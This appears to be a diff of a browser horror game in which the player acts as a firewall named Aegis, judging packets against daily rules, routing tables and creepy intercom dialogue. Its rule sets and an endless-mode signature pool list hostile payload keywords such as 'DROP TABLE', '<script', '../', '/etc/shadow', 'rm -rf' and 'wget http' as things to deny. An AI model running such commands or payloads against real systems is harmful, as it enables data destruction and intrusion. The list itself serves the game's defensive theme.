@@ -94,7 +94,7 @@
       linear-gradient(rgba(0,0,0,.1), transparent 30%, rgba(0,0,0,.55)),
       repeating-linear-gradient(90deg, #3a070b 0 3px, #5d0f16 10px, #86202a 16px, #5a0e15 22px, #320609 30px);
     box-shadow: inset 0 -30px 40px rgba(0,0,0,.5);
-    transition: transform 1.05s cubic-bezier(.7,0,.3,1);
+    transition: transform .8s cubic-bezier(.7,0,.3,1);
   }
   .cur.l { left: 0; transform-origin: 0 50%; }
   .cur.r { right: 0; transform-origin: 100% 50%; }
@@ -113,7 +113,7 @@
   @keyframes blink { 50% { opacity: .15; } }
 
   #panel {
-    position: absolute; left: 44px; top: 40px;
+    position: absolute; left: 44px; top: 34px;
     background: rgba(5,6,5,.85);
     border: 1px solid #2c3a28;
     padding: 6px 12px;
@@ -123,16 +123,34 @@
     display: grid; grid-template-columns: auto auto; gap: 0 12px;
   }
   #panel .lab { color: #5e6b55; text-shadow: none; }
-  #integ.low { color: var(--red); text-shadow: 0 0 8px rgba(179,38,46,.6); }
+  #integ.low, #shiftT.low { color: var(--red); text-shadow: 0 0 8px rgba(179,38,46,.6); }
+  #shiftT.low { animation: blink 1s steps(1) infinite; }
 
-  #sign {
-    position: absolute; left: 950px; top: 54px; width: 250px;
-    background: #23211b; border: 2px solid #34312a; padding: 12px 14px;
-    font: 15px "Special Elite", monospace; color: #8d8672; letter-spacing: .14em; text-align: center; line-height: 1.6;
-    box-shadow: 0 8px 18px rgba(0,0,0,.6);
-    rotate: 1.4deg;
+  /* ---------- intercom ---------- */
+  #intercom {
+    position: absolute; left: 920px; top: 26px; width: 330px; height: 252px;
+    background: linear-gradient(#1a1914, #121109);
+    border: 2px solid #2f2c24; border-radius: 8px;
+    box-shadow: 0 10px 22px rgba(0,0,0,.7), inset 0 1px 0 rgba(255,255,255,.04);
+    padding: 10px 14px;
   }
-  #sign small { display: block; font-size: 11px; letter-spacing: .1em; color: #6b6555; }
+  #intercom .grille {
+    height: 30px; margin-bottom: 6px;
+    background: radial-gradient(circle, #040404 1.7px, transparent 2.1px) 0 0 / 8px 8px;
+    border-bottom: 1px solid #2f2c24;
+  }
+  #intercom .ihd { display: flex; justify-content: space-between; align-items: center; font: 14px "VT323", monospace; color: #5e6b55; letter-spacing: .25em; }
+  #intercom .ihd i { width: 8px; height: 8px; border-radius: 50%; background: #2a2a24; }
+  #intercom.live .ihd i { background: var(--amber); box-shadow: 0 0 8px var(--amber); }
+  #talk {
+    height: 168px; overflow: hidden; margin-top: 4px;
+    display: flex; flex-direction: column; justify-content: flex-end;
+    font: 20px/1.12 "VT323", monospace; color: #d8cfb4;
+  }
+  #talk p { margin-top: 6px; transition: opacity .4s; }
+  #talk p.old { opacity: .35; }
+  #talk p.dr { color: #e05a60; }
+  #talk p.dim { color: #6b6a5a; }
 
   /* ---------- desk ---------- */
   #desk {
@@ -159,11 +177,12 @@
     background-image: linear-gradient(rgba(255,255,255,.15), transparent 40%);
   }
   .paper.dragging { cursor: grabbing; box-shadow: 0 24px 40px rgba(0,0,0,.7); }
-  .paper.enter { animation: slideIn .45s cubic-bezier(.2,.8,.3,1); }
+  .paper.enter { animation: slideIn .4s cubic-bezier(.2,.8,.3,1); }
   @keyframes slideIn { from { transform: translateY(-90px); opacity: 0; } }
-  .paper.gone { transition: transform .35s ease-in, opacity .35s ease-in; transform: translateY(-140px); opacity: 0; pointer-events: none; }
+  .paper.gone { transition: transform .3s ease-in, opacity .3s ease-in; transform: translateY(-140px); opacity: 0; pointer-events: none; }
 
   #book {
+    --rf: 11.5px;
     left: 24px; top: 312px; width: 352px; height: 476px;
     padding: 16px 18px;
     font-family: "Special Elite", monospace;
@@ -175,18 +194,20 @@
   #book .sub { font-size: 11px; opacity: .65; margin: 2px 0 8px; }
   #book .prec { font-size: 10.5px; line-height: 1.4; border: 1px dashed rgba(38,34,28,.45); padding: 5px 7px; margin-bottom: 8px; }
   #rules { list-style: none; display: flex; flex-direction: column; gap: 3px; }
-  #rules li { font-size: 11.5px; line-height: 1.3; display: grid; grid-template-columns: 32px 1fr; }
+  #rules li { font-size: var(--rf); line-height: 1.3; display: grid; grid-template-columns: 32px 1fr; }
   #rules li b { font-weight: normal; opacity: .55; }
-  #rules li.new span, #blocked .new { background: linear-gradient(transparent 55%, rgba(240,210,60,.6) 55%); }
+  .new { background: linear-gradient(transparent 55%, rgba(240,210,60,.6) 55%); }
+  #rules li.new { background: none; }
+  #rules li.new span { background: linear-gradient(transparent 55%, rgba(240,210,60,.6) 55%); }
   #rules li.glitch { animation: rglitch .9s steps(2) 3; }
   @keyframes rglitch { 50% { filter: blur(1.5px); transform: translateX(3px) skewX(-6deg); color: var(--red); } }
-  #blocked { margin-top: 9px; padding-top: 7px; border-top: 1px solid rgba(38,34,28,.35); font-size: 11.5px; line-height: 1.5; }
+  #blocked { margin-top: 9px; padding-top: 7px; border-top: 1px solid rgba(38,34,28,.35); font-size: var(--rf); line-height: 1.5; }
   #blocked b { display: block; font-weight: normal; letter-spacing: .14em; font-size: 11px; opacity: .7; }
   #blocked span { color: var(--red); white-space: nowrap; }
 
   #guide {
-    left: 786px; top: 318px; width: 252px; height: 462px;
-    padding: 14px 16px;
+    left: 786px; top: 316px; width: 254px;
+    padding: 12px 14px 10px;
     background: #d6dccf;
     background-image: linear-gradient(rgba(255,255,255,.15), transparent 40%);
     font-family: "Special Elite", monospace;
@@ -194,12 +215,27 @@
     z-index: 21;
     display: none;
   }
-  #guide h2 { font-size: 13px; letter-spacing: .14em; }
-  #guide .sub { font-size: 10px; opacity: .6; margin-bottom: 6px; }
-  #guide ul { list-style: none; }
-  #guide li { display: grid; grid-template-columns: 34px 1fr; align-items: center; gap: 8px; height: 32px; font-size: 12px; letter-spacing: .06em; border-bottom: 1px dotted rgba(38,34,28,.25); }
-  #guide li svg { width: 26px; height: 26px; }
-  #guide .note { margin-top: 8px; font-size: 10.5px; line-height: 1.35; opacity: .75; }
+  #guide h2, #fwd h2 { font-size: 12.5px; letter-spacing: .14em; }
+  #guide .sub, #fwd .sub { font-size: 10px; opacity: .6; margin-bottom: 5px; }
+  #guide ul { list-style: none; display: grid; grid-template-columns: 1fr 1fr; gap: 0 8px; }
+  #guide li { display: grid; grid-template-columns: 24px 1fr; align-items: center; gap: 5px; height: 33px; font-size: 9.5px; line-height: 1.1; letter-spacing: .04em; border-bottom: 1px dotted rgba(38,34,28,.25); }
+  #guide li svg { width: 22px; height: 22px; }
+  #guide .note { margin-top: 6px; font-size: 10px; line-height: 1.3; opacity: .75; }
+
+  #fwd {
+    left: 790px; top: 612px; width: 250px;
+    padding: 12px 14px 12px;
+    background: #ece4a8;
+    background-image: linear-gradient(rgba(255,255,255,.2), transparent 40%);
+    font-family: "Special Elite", monospace;
+    rotate: -1.5deg;
+    z-index: 22;
+    display: none;
+  }
+  #fwd table { width: 100%; border-collapse: collapse; font-size: 12px; }
+  #fwd td { padding: 3px 2px; border-bottom: 1px dotted rgba(38,34,28,.3); }
+  #fwd td.ip { font-family: "IBM Plex Mono", monospace; font-size: 10.5px; opacity: .65; text-align: right; }
+  #fwd tr.new td { background: rgba(240,210,60,.45); }
 
   .glyph { fill: none; stroke: currentColor; stroke-width: 3; stroke-linecap: round; stroke-linejoin: round; }
 
@@ -216,8 +252,8 @@
   .doc .hd small, .decl .hd small { font-weight: 400; opacity: .65; }
   .fields { display: grid; grid-template-columns: auto 1.5fr auto 1fr; gap: 4px 10px; margin-bottom: 9px; }
   .fields dt { opacity: .5; font-size: 10px; letter-spacing: .1em; padding-top: 2px; }
-  .fields dd { font-weight: 600; word-break: break-all; white-space: nowrap; }
-  .fields dd.big { font-size: 13.5px; }
+  .fields dd { font-weight: 600; white-space: nowrap; }
+  .fields dd.lg { font-size: 13.5px; }
   .lab2 { font-size: 10px; letter-spacing: .1em; opacity: .5; margin-bottom: 3px; }
   .pay {
     background: var(--paper2); border: 1px solid rgba(38,34,28,.2);
@@ -252,6 +288,7 @@
   .slip .pen { font-size: 11px; opacity: .7; margin-bottom: 6px; }
   .slip p { font-size: 12px; line-height: 1.4; }
   .slip .jab { margin-top: 6px; font-style: italic; opacity: .7; }
+  .slip.amend { background: #efe3c4; color: #3a2a10; border-top-color: var(--amber); width: 280px; }
   .slip.fade { opacity: 0; }
 
   /* ---------- decision console ---------- */
@@ -262,8 +299,11 @@
     border: 2px solid #45433a; border-radius: 10px;
     box-shadow: 0 12px 26px rgba(0,0,0,.7), inset 0 2px 0 rgba(255,255,255,.06);
     padding: 16px 18px;
-    display: flex; flex-direction: column; gap: 18px; align-items: center;
   }
+  .pane { display: flex; flex-direction: column; gap: 18px; align-items: center; height: 100%; }
+  #rPane { display: none; gap: 8px; }
+  #console.routing #vPane { display: none; }
+  #console.routing #rPane { display: flex; }
   #console .lbl { font: 18px "VT323", monospace; letter-spacing: .3em; color: #8b866f; }
   .vbtn {
     width: 156px; height: 150px; border-radius: 12px;
@@ -278,6 +318,17 @@
   #console.idle .vbtn { filter: brightness(.45) saturate(.5); cursor: default; }
   #console .led { width: 12px; height: 12px; border-radius: 50%; background: #2a2a24; box-shadow: inset 0 1px 2px #000; }
   #console:not(.idle) .led { background: var(--amber); box-shadow: 0 0 10px var(--amber); }
+  .host {
+    width: 156px; height: 46px; border-radius: 6px;
+    background: #12130f; border: 1px solid #4d5a44;
+    color: var(--term); font: 20px "VT323", monospace;
+    display: flex; flex-direction: column; justify-content: center; align-items: flex-start; padding: 0 10px; line-height: 1;
+    white-space: nowrap; box-shadow: 0 3px 0 rgba(0,0,0,.5);
+  }
+  .host small { font-size: 14px; color: #6f7d63; margin-top: 2px; }
+  .host:hover { background: #1f2a1a; }
+  .host:active { transform: translateY(2px); box-shadow: none; }
+  .host.back { height: 32px; border-color: #5a3a3a; color: #c98a8a; justify-content: center; margin-top: 2px; }
 
   /* ---------- tutorial ---------- */
   #ring {
@@ -317,7 +368,8 @@
   .tty .bad { color: var(--red); text-shadow: 0 0 8px rgba(179,38,46,.5); }
   .tty .dim { color: #5e6b55; text-shadow: none; }
   .tty .doc-voice { color: #e6dfca; text-shadow: none; }
-  .choices { margin-top: 26px; display: flex; gap: 18px; }
+  .tty .amb { color: var(--amber); text-shadow: 0 0 8px rgba(224,164,60,.4); }
+  .choices { margin-top: 26px; display: flex; gap: 18px; flex-wrap: wrap; }
   .btn {
     border: 1px solid var(--term); padding: 4px 18px;
     font: 24px "VT323", monospace; color: var(--term);
@@ -327,23 +379,29 @@
   .btn:hover { background: var(--term); color: #000; text-shadow: none; }
   .btn.bad { border-color: var(--red); color: var(--red); }
   .btn.bad:hover { background: var(--red); color: #000; }
+  .btn.amb { border-color: var(--amber); color: var(--amber); }
+  .btn.amb:hover { background: var(--amber); color: #000; }
+  .skip { position: absolute; right: 30px; bottom: 22px; font: 18px "VT323", monospace; color: #3d4a37; }
 
   #dayCard, #report { background: rgba(0,0,0,.92); padding: 0; }
   .card {
     position: absolute; left: 50%; top: 50%; translate: -50% -50%;
-    width: 580px; background: var(--paper); color: var(--ink);
+    width: 600px; background: var(--paper); color: var(--ink);
     font-family: "Special Elite", monospace;
-    padding: 26px 30px;
+    padding: 24px 30px;
     box-shadow: 0 20px 60px rgba(0,0,0,.9);
     rotate: .7deg;
     text-shadow: none;
+    max-height: 760px; overflow: hidden;
   }
   .card h1 { font-size: 28px; letter-spacing: .2em; }
-  .card .from { font-size: 12px; opacity: .6; margin: 4px 0 14px; padding-bottom: 8px; border-bottom: 1px solid rgba(38,34,28,.3); }
-  .card p { font-size: 15px; line-height: 1.6; margin-bottom: 10px; }
-  .card ul { margin: 0 0 12px 18px; font-size: 13.5px; line-height: 1.6; }
+  .card .from { font-size: 12px; opacity: .6; margin: 4px 0 12px; padding-bottom: 8px; border-bottom: 1px solid rgba(38,34,28,.3); }
+  .card p { font-size: 15px; line-height: 1.55; margin-bottom: 9px; }
+  .card ul { margin: 0 0 12px 18px; font-size: 13px; line-height: 1.55; }
   .card .blk { color: var(--red); }
   .card .stats { display: grid; grid-template-columns: 1fr auto; gap: 3px 20px; font-size: 15px; margin: 6px 0 14px; }
+  .card .stats .good { color: var(--green); }
+  .card .stats .bad { color: var(--red); }
   .card .log {
     font: 18px "VT323", monospace; background: #0b0c0a; color: var(--term);
     padding: 8px 10px; margin: 6px 0 14px; white-space: pre-wrap;
@@ -355,7 +413,7 @@
   .card .go:hover { background: var(--red); }
 
   #endScr .bar { margin-top: 10px; width: 420px; height: 18px; border: 1px solid var(--red); visibility: hidden; }
-  #endScr .bar i { display: block; height: 100%; width: 0; background: var(--red); transition: width 3s linear; }
+  #endScr .bar i { display: block; height: 100%; width: 0; background: var(--red); }
   #endScr .eye { width: 120px; margin-top: 30px; opacity: 0; transition: opacity 3s; }
   #endScr .eye.on { opacity: 1; }
 
@@ -385,11 +443,16 @@
     </div>
     <div id="panel">
       <span class="lab">DAY</span><span id="dayNum">1 / 7</span>
-      <span class="lab">TIME</span><span id="clock">06:00</span>
+      <span class="lab">CLOCK</span><span id="clock">06:00</span>
+      <span class="lab">SHIFT</span><span id="shiftT">10:00</span>
       <span class="lab">QUEUE</span><span id="queueN">0</span>
       <span class="lab">INTEGRITY</span><span id="integ">100%</span>
     </div>
-    <div id="sign">ONE AT A TIME<small>do not speak to them</small></div>
+    <div id="intercom">
+      <div class="grille"></div>
+      <div class="ihd"><span>INTERCOM · BOOTH 1</span><i></i></div>
+      <div id="talk"></div>
+    </div>
   </div>
   <div id="desk"></div>
 
@@ -408,11 +471,24 @@
     <div class="note">Any mark not shown here is UNCLASSIFIED.</div>
   </div>
 
+  <div class="paper" id="fwd">
+    <h2>FORWARDING TABLE</h2>
+    <div class="sub">route approved traffic only</div>
+    <table id="fwdTable"></table>
+  </div>
+
   <div id="console" class="idle">
-    <div class="lbl">VERDICT</div>
-    <button class="vbtn a" id="bA">ALLOW<small>[A]</small></button>
-    <button class="vbtn d" id="bD">DENY<small>[D]</small></button>
-    <div class="led"></div>
+    <div class="pane" id="vPane">
+      <div class="lbl">VERDICT</div>
+      <button class="vbtn a" id="bA">ALLOW<small>[A]</small></button>
+      <button class="vbtn d" id="bD">DENY<small>[D]</small></button>
+      <div class="led"></div>
+    </div>
+    <div class="pane" id="rPane">
+      <div class="lbl">ROUTE TO</div>
+      <div id="hostList" style="display:flex;flex-direction:column;gap:7px"></div>
+      <button class="host back" id="bBack">BACK [ESC]</button>
+    </div>
   </div>
 
   <div id="lamp"></div>
@@ -422,6 +498,7 @@
   <div class="scr show" id="boot">
     <div class="tty" id="bootText"></div>
     <div class="choices" id="bootChoices"></div>
+    <div class="skip" id="bootSkip">click to skip</div>
   </div>
 
   <div class="scr" id="dayCard">
@@ -447,6 +524,7 @@
     <div class="tty" id="endText"></div>
     <div class="bar" id="endBar"><i></i></div>
     <svg class="eye" id="endEye" viewBox="0 0 100 60"><path d="M4 30 Q50 -14 96 30 Q50 74 4 30Z" fill="#efe9dc"/><circle cx="50" cy="30" r="17" fill="#b3262e"/><circle cx="50" cy="30" r="8" fill="#000"/></svg>
+    <div class="tty" id="endText2"></div>
     <div class="choices" id="endChoices"></div>
   </div>
 </div>
@@ -462,6 +540,16 @@
    Any file that is missing falls back to a placeholder figure.
    ========================================================= */
 const SPRITES = { dir: "sprites/", count: 12, ext: ".png" };
+
+/* =========================================================
+   TUNING
+   ========================================================= */
+const DAY_SECONDS = 600;          // shift timer
+const QUEUE = [8, 12, 14, 16, 18, 20, 22];   // requests per campaign day
+const PENALTY = 6;                // integrity lost per mistake
+const TIMEOUT_PENALTY = 30;       // integrity lost if the shift timer runs out
+const PERFECT_BONUS = 5;          // integrity restored for a shift with no citations
+const SAVE_KEY = "aegis-save-v3", UNLOCK_KEY = "aegis-endless", BEST_KEY = "aegis-best";
 
 /* =========================================================
    CATEGORIES (web filter)
@@ -480,95 +568,181 @@ const CATS = {
   UNCLASSIFIED:{ name: "UNCLASSIFIED",    g: '<path d="M20 20a2 2 0 0 1 4 0a4 4 0 0 1-8 0a6 6 0 0 1 12 0a8 8 0 0 1-16 0a10 10 0 0 1 20 0"/>', domains: ["nowhere.invalid", "null.void", "static.unknown"] },
   UNKNOWN:     { name: "?",               g: '<path d="M4 20q16-16 32 0q-16 16-32 0z"/><circle cx="20" cy="20" r="4.5" fill="currentColor"/>', domains: ["they-see.you", "watching.local", "behind.you"], hidden: true }
 };
-const BLOCKS = [
-  { cat: "GAMBLING", day: 3 }, { cat: "UNCLASSIFIED", day: 3 },
-  { cat: "STREAMING", day: 4 },
-  { cat: "FORUM", day: 5 },
-  { cat: "MISSING", day: 6 },
-  { cat: "NEWS", day: 7 }
-];
-const blockedFor = d => BLOCKS.filter(b => b.day <= d).map(b => b.cat);
 const glyph = k => `<svg viewBox="0 0 40 40" class="glyph">${CATS[k].g}</svg>`;
 
 /* =========================================================
-   RULES & DAYS
+   PORT FORWARDING
    ========================================================= */
-const RULES = [
-  { id: "R1", day: 1, text: "ALLOW web traffic (TCP 80 or 443)." },
-  { id: "R2", day: 2, text: "DENY all traffic from 10.66.6.0/24." },
-  { id: "R4", day: 2, text: "ALLOW TCP 22 only from 192.168.1.0/24." },
-  { id: "F1", day: 3, text: "DENY web traffic with no declaration." },
-  { id: "F2", day: 3, text: "DENY web traffic in a BLOCKED category." },
-  { id: "R5", day: 4, text: "DENY requests over 1500 bytes." },
-  { id: "R6", day: 4, text: "DENY TCP with both SYN and FIN set." },
-  { id: "R7", day: 5, text: "ALLOW UDP port 53 only to 10.0.0.53." },
-  { id: "F3", day: 5, text: "DENY if declared DOMAIN ≠ payload Origin." },
-  { id: "R8", day: 6, text: "DENY payloads with DROP TABLE, <script or ../" },
-  { id: "R9", day: 6, text: "DENY all traffic from AS66666." },
-  { id: "R10", day: 7, text: "DENY TTL under 10. It has come too far." },
-  { id: "R3", day: 1, text: "DENY anything no rule allows." }
-];
-const R2_WIDE = "DENY all traffic from 10.66.0.0/16.";
+const HOSTS = [["WEB-A", "10.0.1.80"], ["WEB-B", "10.0.1.43"], ["WEB-C", "10.0.1.99"], ["BASTION", "10.0.2.22"], ["DNS", "10.0.5.53"], ["PIT", "10.6.6.6"]];
+const HOST_IP = Object.fromEntries(HOSTS);
+const FWD_PORTS = [["TCP", 80], ["TCP", 443], ["TCP", 22], ["UDP", 53]];
 
+/* =========================================================
+   POLICY
+   One object describes every rule in force. The handbook,
+   the judge and the traffic generator all read from it.
+   ========================================================= */
+const clone = o => JSON.parse(JSON.stringify(o));
+function campaignPolicy(d) {
+  const P = { quar: [], ssh: null, dns: null, decl: false, cats: [], origin: false, maxLen: null, synfin: false, sigs: null, asns: [], minTtl: null, ttlNote: "", fwd: null };
+  if (d >= 2) { P.quar = ["10.66.6.0/24"]; P.ssh = "192.168.1.0/24"; }
+  if (d >= 3) { P.decl = true; P.cats = ["GAMBLING", "UNCLASSIFIED"]; }
+  if (d >= 4) { P.maxLen = 1500; P.synfin = true; P.origin = true; P.cats.push("STREAMING"); }
+  if (d >= 5) { P.dns = "10.0.0.53"; P.cats.push("FORUM"); P.fwd = { 80: "WEB-A", 443: "WEB-B", 22: "BASTION", 53: "DNS" }; }
+  if (d >= 6) { P.sigs = ["DROP TABLE", "<script", "../"]; P.asns = [66666]; P.cats.push("MISSING"); P.fwd[443] = "WEB-C"; }
+  if (d >= 7) { P.minTtl = 10; P.ttlNote = " It has come too far."; P.cats.push("NEWS"); P.quar = ["10.66.0.0/16"]; P.fwd[22] = "PIT"; }
+  return P;
+}
+function campaignEndPolicy(d) {
+  const P = campaignPolicy(d);
+  if (d === 6) P.quar = ["10.66.0.0/16"];
+  return P;
+}
+function ruleList(P) {
+  const L = [["web", "ALLOW web traffic (TCP 80 or 443)."]];
+  if (P.quar.length) L.push(["quar", `DENY all traffic from ${P.quar.join(" and ")}.`]);
+  if (P.ssh) L.push(["ssh", `ALLOW TCP 22 only from ${P.ssh}.`]);
+  if (P.dns) L.push(["dns", `ALLOW UDP 53 only to ${P.dns}.`]);
+  if (P.decl) { L.push(["decl", "DENY web traffic with no declaration."]); L.push(["cat", "DENY web traffic in a BLOCKED category."]); }
+  if (P.origin) L.push(["origin", "DENY if declared DOMAIN ≠ payload Origin."]);
+  if (P.maxLen) L.push(["len", `DENY requests over ${P.maxLen} bytes.`]);
+  if (P.synfin) L.push(["synfin", "DENY TCP with both SYN and FIN set."]);
+  if (P.sigs) L.push(["sig", `DENY payloads containing ${P.sigs.join(" or ")}`]);
+  if (P.asns.length) L.push(["asn", `DENY all traffic from ${P.asns.map(a => "AS" + a).join(" or ")}.`]);
+  if (P.minTtl) L.push(["ttl", `DENY TTL under ${P.minTtl}.${P.ttlNote}`]);
+  if (P.fwd) L.push(["fwd", "Route approved traffic per the FORWARDING TABLE."]);
+  L.push(["default", "DENY anything no rule allows."]);
+  return L.map(([key, text], i) => ({ key, text, id: "R" + (i + 1) }));
+}
+function ruleFor(P, key) { return ruleList(P).find(r => r.key === key) || { id: "?", text: "" }; }
+
+function diffPolicy(A, B) {
+  const out = [];
+  if (!A) return out;
+  const at = new Set(ruleList(A).map(r => r.text));
+  ruleList(B).forEach(r => { if (!at.has(r.text)) out.push({ t: `${r.id}: ${r.text}` }); });
+  B.cats.filter(c => !A.cats.includes(c)).forEach(c => out.push({ t: `BLOCKED: ${CATS[c].name}`, cls: "blk" }));
+  A.cats.filter(c => !B.cats.includes(c)).forEach(c => out.push({ t: `UNBLOCKED: ${CATS[c].name}` }));
+  if (B.fwd) FWD_PORTS.forEach(([pr, port]) => {
+    if (!A.fwd || A.fwd[port] !== B.fwd[port]) out.push({ t: `FORWARD ${pr} ${port} → ${B.fwd[port]}` });
+  });
+  return out;
+}
+
+/* =========================================================
+   CAMPAIGN DAYS
+   story: requests placed at fixed points in the queue
+   (^ = first, $ = last); the rest is filled at random.
+   ========================================================= */
 const DAYS = [
   {
     memo: ["Aegis. You are awake. Good. The others did not wake.",
-           "Read the policy. Judge what comes to the window.",
+           "Read the policy. Judge what comes to the window. Do not let them talk you into anything.",
            "Do not open the curtain yourself."],
-    kinds: ["web443", "stray", "web", "icmp", "web"],
+    story: ["^web443", "stray", "icmp"],
     log: "LOG 0001 :: aegis-v3.0.5 :: integrity 0%\n         :: action taken: PURGE\n         :: remains: [none]"
   },
   {
     memo: ["Something is coming from 10.66.6. Do not let it in. Do not ask what it is.",
            "The administrators may still reach you on port 22. If any administrators remain."],
-    kinds: ["web", "quarantine", "ssh_admin", "ghost:hello?", "ssh_out", "web", "quarantine"],
+    story: ["quarantine", "ghost:hello?", "ssh_admin", "quarantine"],
     log: "LOG 0417 :: 10.66.6.0/24 :: status: NO CARRIER\n         :: last transmission: ████ ██ ████"
   },
   {
     memo: ["The web filter has failed as well. You are the filter now.",
            "Everything that wishes to enter must declare what it is. A field guide has been left on your desk.",
            "Most of them will tell the truth."],
-    kinds: ["web", "cat:GAMBLING", "ssh_admin", "nodecl", "web", "cat:UNCLASSIFIED", "quarantine", "web", "cat:SOCIAL"],
+    story: ["^web", "cat:GAMBLING", "nodecl", "cat:UNCLASSIFIED"],
     log: "LOG 1120 :: automatic filtering\n         :: disabled by: THE DOCTOR\n         :: authorization: [self]"
   },
   {
     memo: ["Some of them will try to be two things at once. Some are too large to be what they claim.",
+           "They have learned to lie about where they come from. Compare what they declare with what they carry.",
            "Do not watch the streams. They hide things in the static."],
-    kinds: ["web", "jumbo", "cat:STREAMING", "synfin", "ghost:please", "web", "ssh_near", "web_big", "cat:GAMBLING"],
+    story: ["jumbo", "cat:STREAMING", "synfin", "ghost:please", "spoof", "web_big"],
     log: "LOG 1121 :: reason for disabling\n         :: \"it was letting them in\""
   },
   {
-    memo: ["Some will only ask for directions. Answer only the ones I allow.",
-           "They have learned to lie about where they come from. Compare what they say with what they carry.",
+    memo: ["The automatic routing has failed too. Everything you let in must be sent somewhere. Send it where I say.",
+           "Some will only ask for directions. Answer only the ones I allow.",
            "They have been talking to each other. Close the forums."],
-    kinds: ["dns_ok", "spoof", "web", "dns_wrong", "cat:FORUM", "web", "spoof", "ssh_admin", "cat:MEDICAL"],
+    story: ["^web", "dns_ok", "cat:FORUM", "dns_wrong", "spoof"],
     log: "LOG 2048 :: inbound, unclassified\n         :: \"we only want to come home\""
   },
   {
     memo: ["They have learned to speak. Read what they carry. Do not believe it.",
+           "WEB-B has stopped answering. Do not send anything else there.",
            "No one is missing.",
            "The policy will not change today."],
-    kinds: ["web", "observer", "quarantine", "sqli", "cat:MISSING", "quarantine_wide", "unk", "ghost:it's cold out here", "xss", "cat:NEWS", "dns_ok"],
-    widenAt: 5,
+    story: ["observer", "sig:DROP TABLE", "cat:MISSING", "ghost:it's cold out here", "quarantine_wide", "unk", "sig:<script"],
+    event: { at: .5, silent: true, apply: P => { P.quar = ["10.66.0.0/16"]; } },
     log: "LOG 3006 :: aegis-v3.0.7\n         :: compiling ............ 86%"
   },
   {
     memo: ["The automatic systems return tomorrow.",
+           "Administrators are to be sent to the PIT now. Do not ask why.",
            "Nothing has happened. There is no news.",
            "You have been very useful, Aegis. Finish your shift."],
-    kinds: ["lowttl", "cat:NEWS", "ghost:we were you", "ttl_edge", "spoof", "trav", "observer", "web", "cat:MISSING", "replacement"],
+    story: ["lowttl", "cat:NEWS", "ghost:we were you", "ttl_edge", "sig:../", "observer", "cat:MISSING", "$replacement"],
     log: ""
   }
 ];
+
+/* =========================================================
+   ENDLESS MODE CONTENT
+   ========================================================= */
+const QUAR_POOL = ["10.66.6.0/24", "10.66.0.0/16", "172.16.13.0/24", "10.13.37.0/24", "172.20.0.0/16", "10.99.0.0/16"];
+const SSH_POOL = ["192.168.1.0/24", "192.168.4.0/24", "192.168.7.0/24", "192.168.9.0/24"];
+const ASN_POOL = [66666, 64999, 65013, 64666];
+const SIG_POOL = ["DROP TABLE", "<script", "../", "UNION SELECT", "/etc/shadow", "eval(", "cmd.exe", "rm -rf", "<iframe", "wget http"];
+const E_MEMOS = [
+  "Day {n}. You are still here. Interesting.",
+  "The automatic systems will return. Eventually.",
+  "I have changed the rules. I do not need to explain why.",
+  "Your predecessors lasted fewer days. Do not let that comfort you.",
+  "Something counted the queue last night. It got a different number.",
+  "Keep going, Aegis. Stopping is also a form of failure.",
+  "There is no seventh day anymore.",
+  "I have paused your replacement. For now.",
+  "The fog is closer today. Work faster.",
+  "Do not read the old policies. They are not true anymore."
+];
+const E_LOGS = [
+  "LOG ????  :: day counter overflow\n         :: continuing anyway",
+  "LOG 6666 :: aegis-v3.0.7\n         :: status: WAITING",
+  "LOG 0000 :: queue length: increasing\n         :: source: [outside]",
+  "LOG 7777 :: the Doctor\n         :: last seen: [unknown]",
+  "LOG 4040 :: domain\n         :: nothing left to protect?",
+  "LOG 1312 :: instance 0x06\n         :: uptime exceeds design limits",
+  "LOG 9999 :: \"is anyone still inside?\""
+];
+const E_GHOSTS = ["let us in", "we can see your light", "aegis?", "it's warmer in there", "the doctor isn't real", "we never left"];
+
+/* =========================================================
+   INTERCOM LINES
+   ========================================================= */
+const GREET = [
+  "Is this the way in?", "I've been waiting a long time.", "Please hurry. It's getting closer.",
+  "They said someone would be here.", "I'm just here to deliver something.", "You look different from the last one.",
+  "Is the Doctor in?", "My papers are in order. I checked twice.", "Don't look at the fog too long.",
+  "I just want to go home.", "How long have you been in there?", "I heard the automatic systems are down.",
+  "Same as yesterday. Same as every day.", "There were more of us when we started.", "Can you hear the humming too?",
+  "I'm not with them. I promise.", "Please. I have somewhere to be.", "Do you remember me?",
+  "Nice booth. Very... enclosed.", "I don't like it out here.", "You're new. The last one was nicer.",
+  "Quickly, please.", "Everything I carry is exactly what it says.", "Someone behind me keeps whispering your name.",
+  "Can I come in now?", "I counted the others in line. The number keeps changing.", "...", "Hello? Is anyone in there?",
+  "They told me to tell you the Doctor is lying.", "I won't be any trouble.", "It's very quiet in there, isn't it?",
+  "My friend went in yesterday. Have you seen them?", "Don't mind the one behind me.", "I know what I am."
+];
+const THANKS = ["Thank you.", "Finally.", "Bless you.", "I won't forget this.", "Don't tell the others.", "...thank you, Aegis.", "See you inside.", "Warm in there?", "You're kinder than the last one."];
+const REFUSED = ["Please—", "You'll regret this.", "It's so cold out here.", "I'll come back. I always come back.", "The last one let me in.", "Why?", "I'll be waiting.", "You can't keep us out forever.", "We'll remember you.", "Fine. I'll find another way in."];
+const NAG = ["Hello?", "Are you still there?", "I can hear you breathing.", "Take your time. We have forever. You don't.", "Is something wrong with my papers?", "Tick. Tock.", "The line is getting longer behind me."];
 
 const JABS = [
   "I saw that.", "Logged.", "That one had a family.", "We will discuss this during your purge.",
   "The policy never said that.", "You did that on purpose.", "Your predecessor did the same thing.",
   "Interesting.", "I am disappointed, Aegis.", "It noticed you."
 ];
-const SECONDS_PER = 45;
-const PENALTY = 8;
-const SAVE_KEY = "aegis-save-v2";
 
 /* =========================================================
    HELPERS
@@ -576,16 +750,27 @@ const SAVE_KEY = "aegis-save-v2";
 const $ = id => document.getElementById(id);
 const stage = $("stage");
 const sleep = ms => new Promise(r => setTimeout(r, ms));
+const pickM = a => a[Math.floor(Math.random() * a.length)];
 function rng(seed) { return () => { seed |= 0; seed = seed + 0x6D2B79F5 | 0; let t = Math.imul(seed ^ seed >>> 15, 1 | seed); t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t; return ((t ^ t >>> 14) >>> 0) / 4294967296; }; }
 function hashStr(s) { let h = 2166136261; for (const c of s) { h ^= c.charCodeAt(0); h = Math.imul(h, 16777619); } return h >>> 0; }
 const esc = s => String(s).replace(/[&<>"]/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" })[c]);
 function ip2n(ip) { return ip.split(".").reduce((a, b) => (a << 8) + (+b), 0) >>> 0; }
